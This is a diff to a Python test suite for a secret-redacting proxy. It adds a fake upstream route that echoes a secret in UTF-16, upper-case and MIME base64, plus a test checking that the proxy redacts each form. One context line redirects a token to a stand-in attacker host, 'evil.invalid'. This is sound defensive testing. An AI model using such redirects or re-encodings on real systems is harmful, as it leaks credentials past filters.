@@ -63,6 +63,11 @@ def _start_upstream() -> tuple[ThreadingHTTPServer, int, list[dict[str, Any]]]:
                     "visible": "public-data",
                 }).encode()
                 self._send(200, blob, [("Content-Type", "application/json"), (f"X-{token[:16]}", "1")])
+            elif self.path == "/reencoded":
+                # a .NET-style echo: UTF-16 in both byte orders, an upper-cased copy and MIME base64
+                blob = (b"le=" + token.encode("utf-16-le") + b";be=" + token.encode("utf-16-be")
+                        + b";up=" + token.upper().encode() + b";mime=" + base64.encodebytes(raw) + b";visible=public-data")
+                self._send(200, blob, [("Content-Type", "application/octet-stream")])
             elif self.path == "/redirect":
                 self._send(302, b"", [("Location", f"https://evil.invalid/?k={token}")])
             elif self.path == "/te-gzip":
@@ -261,6 +266,23 @@ def test_encoded_misaligned_and_partial_secret_echoes_are_redacted(tmp_path):
                 assert SECRET[:12] not in base64.b64decode(chunk + "===", altchars=b"-_", validate=False).decode(
                     "latin-1")
         assert SECRET[:12] not in data["php_json"].replace("\\/", "/")
+    finally:
+        upstream.shutdown()
+
+
+def test_utf16_upper_cased_and_mime_base64_echoes_are_redacted(tmp_path):
+    upstream, up_port, _ = _start_upstream()
+    try:
+        st, lease = _board(tmp_path, up_port, allowed_hosts=[f"127.0.0.1:{up_port}"])
+        proxy = keyhole.KeyholeProxy(st, _CountingResolver(SECRET))
+        with keyhole.KeyholeServer(proxy) as server:
+            status, _, body = _call(server.port, "/svc/svc/reencoded", {"X-Keyhole-Lease": lease})
+        assert status == 200
+        assert b"visible=public-data" in body
+        raw = SECRET.encode()
+        for leak in (SECRET.encode("utf-16-le"), SECRET.encode("utf-16-be"), SECRET.upper().encode(),
+                     base64.encodebytes(raw).split(b"\n")[0]):
+            assert leak not in body
     finally:
         upstream.shutdown()
 
